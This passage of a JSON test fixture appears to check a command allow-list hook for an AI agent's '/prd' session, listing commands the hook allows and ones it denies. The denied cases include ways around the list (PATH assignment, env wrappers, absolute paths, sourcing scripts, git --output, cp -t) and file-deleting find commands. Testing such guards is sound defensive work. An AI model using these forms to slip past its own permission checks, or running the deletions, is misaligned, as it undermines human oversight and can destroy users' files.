+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "tar xf a.tar -C {sandbox}/other"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command tar is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny bash script",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "bash x.sh"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command bash is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny sh script",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "sh x.sh"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command sh is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny relative path command",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "./x.sh"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands run by path (./x, /usr/bin/x, dir/x) cannot be checked: name an allow-listed command instead. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny PATH assignment before git push",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "PATH={sandbox}/prds:$PATH git push origin"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set variables such as PATH that change which program runs: run allow-listed commands without assignments. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny git push without remote",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "git push"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git add, commit and push run only in a product's prd_path checkout that has an origin remote, and git push goes only to origin without force or delete; read forms such as git status, git diff and git log pass. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny env wrapper",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "env git status"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command env is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny source",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "source x.sh"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command source is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny dot",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": ". x.sh"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command . is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny absolute path git",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "/usr/bin/git status"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands run by path (./x, /usr/bin/x, dir/x) cannot be checked: name an allow-listed command instead. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny sed",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "sed -n 1p a.md"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: the command sed is not on the /prd allow-list: Bash may run only cd, git, agent-config, agi, pwd, ls, cat, head, tail, wc, grep, find, mkdir, mv, cp, rm, touch, echo, printf, test and [. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny find -delete",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "find . -delete"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: find may not run -exec, -execdir, -ok, -okdir, -delete, -fprint, -fprint0, -fprintf or -fls. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny find -exec",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "find . -exec rm {} \\;"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: find may not run -exec, -execdir, -ok, -okdir, -delete, -fprint, -fprint0, -fprintf or -fls. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny printf -v",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "printf -v X y"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set variables such as PATH that change which program runs: run allow-listed commands without assignments. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny git log --output",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "git log --output={sandbox}/other/x"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: git may not write files or run commands through --output, git grep -O or --open-files-in-pager. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist deny assignment before ls",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "FOO=1 ls"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: commands may not set variables such as PATH that change which program runs: run allow-listed commands without assignments. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "allowlist allow pwd",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "pwd"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow ls -la",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "ls -la"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow cat a.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "cat a.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow head -n 5 a.md | wc -l",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "head -n 5 a.md | wc -l"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow tail -n 2 a.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "tail -n 2 a.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow mkdir -p docs && touch docs/x.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "mkdir -p docs && touch docs/x.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow grep -rn foo .",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "grep -rn foo ."
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow find . -name '*.md'",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "find . -name '*.md'"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow cp a.md b.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "cp a.md b.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow mv b.md c.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "mv b.md c.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow rm c.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "rm c.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow echo hi > notes.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "echo hi > notes.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow printf 'x' > y.md",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "printf 'x' > y.md"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow test -f a.md && echo ok",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "test -f a.md && echo ok"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "allowlist allow [ -d docs ]",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "[ -d docs ]"
+   },
+   "decision": "allow"
+  },
+  {
+   "name": "deny cp --target-directory outside",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "cp --target-directory={sandbox}/other a.md"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: cp and mv may not use -t or --target-directory: name the destination as the last operand. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "deny cp -t glued outside",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
+    "{sandbox}/prds": {
+     "origin": true
+    },
+    "{sandbox}/other": {
+     "origin": true
+    },
+    "{sandbox}/noorigin": {
+     "origin": false
+    }
+   },
+   "products": [
+    {
+     "id": "alpha",
+     "name": "Alpha",
+     "prd_path": "{sandbox}/prds"
+    },
+    {
+     "id": "beta",
+     "name": "Beta",
+     "prd_path": "{sandbox}/noorigin"
+    }
+   ],
+   "cwd": "{sandbox}/prds",
+   "tool_name": "Bash",
+   "tool_input": {
+    "command": "cp -t{sandbox}/other a.md"
+   },
+   "decision": "deny",
+   "reason": "This session is running /prd: cp and mv may not use -t or --target-directory: name the destination as the last operand. /prd writes only the PRD files in a product's prd_path from products.json (agent-config products list --json). To do other work, start a fresh session (/clear or a new session)."
+  },
+  {
+   "name": "deny mv -rt glued outside",
+   "transcript": [
+    {
+     "type": "user",
+     "message": {
+      "role": "user",
+      "content": "<command-name>/prd</command-name>"
+     }
+    }
+   ],
+   "repos": {
